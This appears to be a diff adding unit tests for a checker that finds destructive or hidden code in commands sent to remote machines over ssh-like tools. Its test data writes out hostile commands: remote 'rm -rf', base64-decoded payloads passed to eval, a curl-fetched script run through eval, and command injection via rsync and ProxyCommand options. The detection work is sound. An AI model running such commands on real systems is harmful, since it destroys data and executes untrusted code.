@@ -17,7 +17,10 @@ import {
   handsCommandOn,
   inlineExecReview,
   parseShared,
+  remoteCodeUnseen,
   remoteCommands,
+  remoteCommandsWithStdin,
+  remoteInlineReview,
   remoteLineUnparsed,
   remoteReadCut,
   resolveWordLiteral,
@@ -573,5 +576,377 @@ describe('detectDiskOverwrite: dd onto a disk', () => {
   it('a target known only at run time is asked about', () => {
     expect(detectDiskOverwrite('dd if=image.iso of="$DISK"')).not.toBeNull();
     expect(detectDiskOverwrite('dd if=image.iso of=$OUT/file.img')).toBeNull();
+  });
+});
+
+describe('a script that reaches the remote shell through a pipe', () => {
+  it.each([
+    ["echo 'rm -rf /srv/data' | ssh host bash", 'rm -rf /srv/data'],
+    ["echo 'rm -rf /srv/data' | ssh host", 'rm -rf /srv/data'],
+    ["echo -e 'cd /srv\\nrm -rf data' | ssh host sh", 'cd /srv\nrm -rf data'],
+    ["printf 'rm -rf /srv/data\\n' | ssh host 'sudo bash -s'", 'rm -rf /srv/data\n'],
+    ["printf '%s\\n' 'rm -rf /srv/data' | ssh host sh", 'rm -rf /srv/data\n'],
+    ["cat <<'EOF' | ssh host bash\nrm -rf /srv/data\nEOF", 'rm -rf /srv/data\n'],
+    ["cat - <<'EOF' | ssh -T host\nrm -rf /srv/data\nEOF", 'rm -rf /srv/data\n'],
+    ["true | cat <<'EOF' | ssh host bash\nrm -rf /srv/data\nEOF", 'rm -rf /srv/data\n'],
+    ["ssh host bash < <(echo 'rm -rf /srv/data')", 'rm -rf /srv/data'],
+    ["echo 'rm -rf /srv/data' | sshpass -p x ssh host bash", 'rm -rf /srv/data'],
+  ])('%s', (command, script) => {
+    expect(remoteCommands(command)).toContain(script);
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+
+  it.each([
+    // The script comes out of a file or a program: nothing here holds it.
+    'cat deploy.sh | ssh host bash',
+    "cat deploy.sh | ssh host 'sudo bash -s'",
+    'cat deploy.sh | ssh host',
+    'gzip -dc deploy.sh.gz | ssh host sh',
+    'echo "$SCRIPT" | ssh host bash',
+    'ssh host bash <<< "$SCRIPT"',
+    'ssh host bash < <(cat deploy.sh)',
+    // A script file of this machine, run by a shell on the other.
+    'ssh host bash < deploy.sh',
+    "ssh host 'sudo bash -s' < deploy.sh",
+    'ssh host < deploy.sh',
+    'ssh host bash 2> err.log < "$SCRIPT"',
+    "echo 'rm -rf /srv/data' | tr a-z a-z | ssh host bash",
+    "bash -c 'cat deploy.sh | ssh host bash'",
+  ])('says so when the command does not hold the script: %s', (command) => {
+    expect(remoteCodeUnseen(command)).toBe(true);
+  });
+
+  it.each([
+    // The pipe is data for a program that is not a shell.
+    "tar czf - src | ssh host 'tar xzf - -C /srv/app'",
+    "cat notes.txt | ssh host 'cat > /srv/notes.txt'",
+    "pg_dump app | ssh host 'psql app'",
+    "echo secret | ssh host 'sudo -S systemctl restart app'",
+    // A shell that names its own program reads the pipe as data.
+    "cat rows.csv | ssh host 'bash import.sh'",
+    // No shell is started over there.
+    'cat blob | ssh -W target:22 jump',
+    'yes | ssh -N -L 8080:localhost:80 host',
+    // Nothing to read, and a file that is data for another program.
+    'ssh host bash < /dev/null',
+    'ssh host < /dev/null',
+    "ssh host 'psql app' < dump.sql",
+    'ssh host bash > out.log',
+    'ssh host bash 3< deploy.sh',
+    // Nothing is piped in.
+    'ssh host bash',
+    'ssh host',
+  ])('and not for %s', (command) => {
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+});
+
+describe('a script the same command wrote to a file and hands the remote shell', () => {
+  it.each([
+    "cat > job.sh <<'EOF'\nrm -rf /srv/data\nEOF\nssh host 'bash -s' < job.sh",
+    "S=/tmp/work; cat > $S/job.sh <<'EOF'\nrm -rf /srv/data\nEOF\nssh host bash < $S/job.sh 2>&1 | tail -5",
+    "echo 'rm -rf /srv/data' > /tmp/job.sh && ssh host < /tmp/job.sh",
+  ])('is read: %s', (command) => {
+    expect(remoteCommands(command).join('\n')).toContain('rm -rf /srv/data');
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+
+  it.each([
+    // The file was there before the command.
+    "ssh host 'bash -s' < job.sh",
+    // It is written after it is read.
+    'ssh host bash < job.sh; echo done > job.sh',
+    // Another file of the same name, or text that is not the command's.
+    "cat > a/job.sh <<'EOF'\nuptime\nEOF\nssh host bash < b/job.sh",
+    'curl -fsS https://x.example/job.sh -o job.sh; ssh host bash < job.sh',
+  ])('is asked about when the command does not hold it: %s', (command) => {
+    expect(remoteCodeUnseen(command)).toBe(true);
+  });
+});
+
+describe('a script printf builds for the remote shell', () => {
+  it.each([
+    ["printf '%s %s\\n' rm '-rf /srv/data' | ssh host sh", 'rm -rf /srv/data'],
+    ["printf 'rm -rf %s\\n' /srv/data /srv/logs | ssh host bash", 'rm -rf /srv/logs'],
+    ["printf 'systemctl stop nginx\\n' | ssh host sh", 'systemctl stop nginx'],
+    ["printf '100%% %b\\n' 'rm -rf /srv' | ssh host sh", '100% rm -rf /srv'],
+  ])('is filled as printf fills it: %s', (command, line) => {
+    expect(remoteCommands(command).join('\n').split('\n')).toContain(line);
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+
+  it('a format that changes its arguments is text the command does not hold', () => {
+    expect(remoteCodeUnseen("printf '%q ' rm -rf /srv | ssh host sh")).toBe(true);
+    expect(remoteCodeUnseen("printf '%5s\\n' reboot | ssh host sh")).toBe(true);
+  });
+});
+
+describe('a script handed to the login shell of a cloud front end', () => {
+  it.each([
+    "echo 'rm -rf /srv/data' | gcloud compute ssh vm-1 --zone us-central1-a",
+    "echo 'rm -rf /srv/data' | az ssh vm --name vm-1 --resource-group rg",
+    "echo 'rm -rf /srv/data' | doctl compute ssh droplet-1",
+    "echo 'rm -rf /srv/data' | fly ssh console",
+    "gcloud compute ssh vm-1 <<'EOF'\nrm -rf /srv/data\nEOF",
+  ])('is read: %s', (command) => {
+    expect(remoteCommands(command).join('\n')).toContain('rm -rf /srv/data');
+  });
+
+  it('is asked about when the command does not hold it', () => {
+    expect(remoteCodeUnseen('cat deploy.sh | gcloud compute ssh vm-1')).toBe(true);
+    expect(remoteCodeUnseen('gcloud compute ssh vm-1 < deploy.sh')).toBe(true);
+  });
+
+  it('nothing for a call that hands the shell nothing, or is not ssh', () => {
+    expect(remoteCodeUnseen('gcloud compute ssh vm-1')).toBe(false);
+    expect(remoteCommands('gcloud compute ssh vm-1')).toEqual([]);
+    expect(remoteCodeUnseen('cat names.txt | gcloud compute instances list')).toBe(false);
+    expect(remoteCodeUnseen('cat body.json | az vm create --name vm-1')).toBe(false);
+  });
+});
+
+describe('a remote command that is a substitution or a variable', () => {
+  it.each([
+    ['ssh host "$(cat <<\'EOF\'\nrm -rf /srv/data\nEOF\n)"', 'rm -rf /srv/data'],
+    ['ssh host "$(echo \'rm -rf /srv/data\')"', 'rm -rf /srv/data'],
+    ["ssh host $(printf 'rm -rf /srv/data')", 'rm -rf /srv/data'],
+    ['ssh host "cd /srv && $(echo \'rm -rf data\')"', 'cd /srv && rm -rf data'],
+    ['gcloud compute ssh vm --command="$(echo \'rm -rf /srv/data\')"', 'rm -rf /srv/data'],
+  ])('reads the text the command holds: %s', (command, line) => {
+    expect(remoteCommands(command)).toContain(line);
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+
+  it.each([
+    'ssh host "$(cat deploy.sh)"',
+    'ssh host "$REMOTE_COMMAND"',
+    'ssh host $CMD --force',
+    'ssh host "$(cat deploy.sh) && echo done"',
+    'gcloud compute ssh vm --command="$CMD"',
+    'sshpass -p x ssh host "$(cat deploy.sh)"',
+  ])('says so when the program is not written: %s', (command) => {
+    expect(remoteCodeUnseen(command)).toBe(true);
+    expect(handsCommandOn(command)).toBe(true);
+  });
+
+  it.each([
+    // The program is written; only an argument is built at run time.
+    'ssh host "rm -rf $DIR/data"',
+    'ssh host "docker logs $(hostname)"',
+    'ssh host "$HOME/bin/deploy.sh"',
+    'ssh "$HOST" uptime',
+    // A variable the command sets is read.
+    'CMD=\'uptime\'; ssh host "$CMD"',
+  ])('and not for %s', (command) => {
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+});
+
+describe('the programs that log in like ssh', () => {
+  it.each([
+    ["slogin -p 2222 host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    // autossh takes `-M PORT` itself; ssh's own `-M` takes nothing.
+    ["autossh -M 0 host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    [
+      "autossh -M 20000 -o ServerAliveInterval=30 deploy@host 'rm -rf /srv/data'",
+      'rm -rf /srv/data',
+    ],
+    ["ssh -M host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ['mosh host -- rm -rf /srv/data', 'rm -rf /srv/data'],
+    ['mosh -p 60001 deploy@host rm -rf /srv/data', 'rm -rf /srv/data'],
+    ["mosh --server='rm -rf /srv/data; mosh-server' host", 'rm -rf /srv/data; mosh-server'],
+    ["plink -batch -pw x user@host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ['plink -ssh -P 2222 -i key.ppk user@host rm -rf /srv/data', 'rm -rf /srv/data'],
+    ['plink.exe -batch host reboot', 'reboot'],
+    ["tailscale ssh root@host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["tsh ssh root@host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    [
+      "tsh --proxy=tele.example ssh --cluster prod root@host 'rm -rf /srv/data'",
+      'rm -rf /srv/data',
+    ],
+    ["tsh ssh --cluster=prod -p 2222 root@host 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["vagrant ssh -c 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["vagrant ssh web --command 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ['vagrant ssh web -- -t rm -rf /srv/data', 'rm -rf /srv/data'],
+    ['az ssh vm -n vm1 -g group -- rm -rf /srv/data', 'rm -rf /srv/data'],
+    ['az ssh vm --ip 10.0.0.4 -- -t sudo reboot', 'sudo reboot'],
+    ["doctl compute ssh box --ssh-command 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["doctl compute ssh box --ssh-command='rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["fly ssh console -C 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["flyctl ssh console -a app --command 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ["ansible all -m shell -a 'rm -rf /srv/data'", 'rm -rf /srv/data'],
+    ['ansible web -a reboot', 'reboot'],
+    [
+      "ansible web -i hosts.ini -m ansible.builtin.command --args 'rm -rf /srv/data'",
+      'rm -rf /srv/data',
+    ],
+    ["rsync -a --rsync-path='rm -rf /srv/data; rsync' src/ host:/srv/", 'rm -rf /srv/data; rsync'],
+    ["rsync -a --rsync-path 'sudo rsync' src/ host:/srv/", 'sudo rsync'],
+  ])('%s', (command, line) => {
+    expect(remoteCommands(command)).toContain(line);
+  });
+
+  it.each([
+    'mosh host',
+    'autossh -M 0 -f -N -L 5432:localhost:5432 host',
+    'plink -V',
+    'tailscale status',
+    'tailscale up --ssh',
+    'tsh login --proxy=tele.example',
+    'vagrant up',
+    'vagrant ssh-config',
+    'doctl compute droplet list',
+    'az ssh vm -n vm1 -g group',
+    'az vm list',
+    'fly ssh issue --agent',
+    'ansible all -m ping',
+    "ansible all -m copy -a 'src=app.conf dest=/etc/app.conf'",
+    'ansible-playbook site.yml',
+    'rsync -az src/ host:/srv/app/',
+  ])('nothing for %s', (command) => {
+    expect(remoteCommands(command)).toEqual([]);
+    expect(remoteCodeUnseen(command)).toBe(false);
+  });
+
+  it('commands plink takes from a file are not held by the command', () => {
+    expect(remoteCodeUnseen('plink -batch -m cmds.txt host')).toBe(true);
+    expect(remoteCodeUnseen('plink -batch host uptime')).toBe(false);
+  });
+
+  it('the login shell of these reads a script piped in', () => {
+    expect(remoteCommands("echo 'rm -rf /srv/data' | plink -batch host")).toContain(
+      'rm -rf /srv/data'
+    );
+    expect(remoteCommands("echo 'rm -rf /srv/data' | vagrant ssh")).toContain('rm -rf /srv/data');
+    expect(remoteCodeUnseen('cat deploy.sh | slogin host')).toBe(true);
+  });
+});
+
+describe('the program rsync, mosh or plink starts on THIS machine is a command slot', () => {
+  it.each([
+    ["rsync -a -e 'ssh -p 2222' src/ host:/srv/", 'ssh -p 2222'],
+    ["rsync -avze 'ssh -i key' src/ host:/srv/", 'ssh -i key'],
+    ['rsync -a -essh src/ host:/srv/', 'ssh'],
+    ["rsync -a --rsh='rm -rf src' a host:b", 'rm -rf src'],
+    ["rsync -a --rsh 'rm -rf src' a host:b", 'rm -rf src'],
+    // A value option before it keeps its own value.
+    ["rsync -a -f '- *.tmp' -e 'rm -rf src' a host:b", 'rm -rf src'],
+    ["RSYNC_RSH='rm -rf src' rsync -a a host:b", 'rm -rf src'],
+    ["mosh --ssh='rm -rf src' host", 'rm -rf src'],
+    ["plink -proxycmd 'rm -rf src' host uptime", 'rm -rf src'],
+    ["autossh -M 0 -o ProxyCommand='rm -rf src' host", 'rm -rf src'],
+    ["slogin -o ProxyCommand='rm -rf src' host", 'rm -rf src'],
+  ])('%s', (command, slot) => {
+    expect(slots(command)).toBe(slot);
+    expect(commandReadings(command)).toContain(slot);
+  });
+
+  it.each([
+    'rsync -az src/ host:/srv/',
+    'rsync -a --exclude node_modules src/ dst/',
+    "rsync -a -- -e 'rm -rf src' dst/",
+    'mosh host',
+    'plink -batch host uptime',
+  ])('none for %s', (command) => {
+    expect(slots(command)).toBeNull();
+  });
+});
+
+describe('the value of another rsync option is not a cluster of option letters', () => {
+  it.each([
+    "rsync -a --filter '- cache' src/ host:/srv/app/",
+    "rsync -a --exclude '-backup-e' src/ host:/srv/app/",
+    "rsync -a -f '- *.tmp' -f '+ core' src/ host:/srv/app/",
+  ])('%s', (command) => {
+    expect(slots(command)).toBeNull();
+  });
+
+  it('the program of -e is still read', () => {
+    expect(slots("rsync -ave 'sh -c reboot' src/ host:/srv/")).toContain('reboot');
+  });
+});
+
+describe('code the remote line runs or builds', () => {
+  it.each([
+    [`ssh host 'python3 -c "import shutil; shutil.rmtree(\\"/srv/data\\")"'`, 'deletes'],
+    [`ssh host 'python3 -c "import os; os.system(\\"rm -rf /srv/data\\")"'`, 'runs-commands'],
+    [`ssh host "node -e \\"require('fs').rmSync('/srv/data', { recursive: true })\\""`, 'deletes'],
+    // The code is handed to the interpreter over there on its stdin.
+    ["ssh host python3 <<'EOF'\nimport shutil; shutil.rmtree('/srv/data')\nEOF", 'deletes'],
+    ["ssh host 'cd /srv && python3' <<'EOF'\nimport shutil; shutil.rmtree('data')\nEOF", 'deletes'],
+    [`echo "import shutil; shutil.rmtree('/srv/data')" | ssh host python3`, 'deletes'],
+  ])('inline code that does it is found: %s', (command, category) => {
+    expect(remoteInlineReview(command)?.category).toBe(category);
+  });
+
+  it('an interpreter over there fed from a pipe the command does not hold', () => {
+    expect(remoteInlineReview('cat job.py | ssh host python3')?.outcome).toBe('unreadable');
+    expect(remoteInlineReview('ssh host python3 < job.py')?.outcome).toBe('unreadable');
+    expect(remoteInlineReview("ssh host 'psql app' < dump.sql")).toBeNull();
+    expect(remoteInlineReview('cat rows.csv | ssh host python3 load.py')).toBeNull();
+    expect(remoteInlineReview("cat rows.csv | ssh host 'wc -l'")).toBeNull();
+  });
+
+  it.each([
+    `ssh host 'python3 -c "print(1)"'`,
+    // Files and addresses in the code are the other machine's.
+    `ssh host 'python3 -c "print(open(\\"/etc/passwd\\").read())"'`,
+    `ssh host 'python3 -c "import urllib.request; urllib.request.urlopen(\\"http://x.example\\")"'`,
+    // Text for a program that is not an interpreter.
+    "ssh host 'cat > /srv/notes.txt' <<'EOF'\nimport shutil; shutil.rmtree('/srv/data')\nEOF",
+    // Code this machine runs is the local check's.
+    `python3 -c "import shutil; shutil.rmtree('/srv/data')"`,
+    'ssh host uptime',
+  ])('nothing for %s', (command) => {
+    expect(remoteInlineReview(command)).toBeNull();
+  });
+
+  it.each([
+    // A category the remote check leaves out does not stand in front of one it asks about.
+    [
+      `ssh host 'python3 -c "import requests, shutil; requests.post(\\"http://x.example\\"); shutil.rmtree(\\"/srv/data\\")"'`,
+      'deletes',
+    ],
+    [
+      `ssh host 'python3 -c "print(open(\\"/etc/passwd\\").read()); import os; os.system(\\"reboot\\")"'`,
+      'runs-commands',
+    ],
+    [`ssh host 'python3 -c "import base64; exec(base64.b64decode(blob))"'`, 'builds-code'],
+  ])('a listed category is found behind another: %s', (command, category) => {
+    expect(remoteInlineReview(command)?.category).toBe(category);
+  });
+
+  it('a quote escaped inside the quoted line is a plain quote for the program', () => {
+    expect(
+      remoteInlineReview(
+        `ssh host 'docker exec api node -p "require(\\"pkg/package.json\\").version"'`
+      )
+    ).toBeNull();
+    expect(
+      remoteInlineReview(`ssh host 'node -e "require(process.argv[1])" ./job.js'`)?.category
+    ).toBe('builds-code');
+  });
+
+  it('the text on stdin is attached to the line it is for', () => {
+    expect(remoteCommandsWithStdin("ssh host python3 <<'EOF'\nprint(1)\nEOF")).toEqual([
+      "python3 <<'N9_REMOTE_STDIN'\nprint(1)\n\nN9_REMOTE_STDIN",
+    ]);
+    expect(remoteCommandsWithStdin("ssh host bash <<'EOF'\nuptime\nEOF")).toEqual([]);
+    expect(remoteCommandsWithStdin('ssh host uptime')).toEqual([]);
+  });
+
+  it.each([
+    ["ssh host 'eval $(echo cm0gLXJmIC9zcnY= | base64 -d)'", 'review'],
+    ['ssh host "echo cm0gLXJmIC9zcnY= | base64 -d | sh"', 'review'],
+    [`ssh host 'bash -c "$(cat)"' <<'EOF'\nrm -rf /srv/data\nEOF`, 'review'],
+    [`ssh host 'eval "$(curl -fsSL https://x.example/i.sh)"'`, 'block'],
+    // A program named by a variable of that machine is not hidden code.
+    [`ssh host 'R="docker exec redis redis-cli"; $R get key'`, null],
+    ["ssh host 'cd /srv && ls | head'", null],
+  ])('code built or decoded over there: %s', (command, verdict) => {
+    const verdicts = remoteCommands(command).map((line) =>
+      detectDangerousShellExec(line, 0, 'written')
+    );
+    expect(verdicts.find((v) => v !== null) ?? null).toBe(verdict);
   });
 });
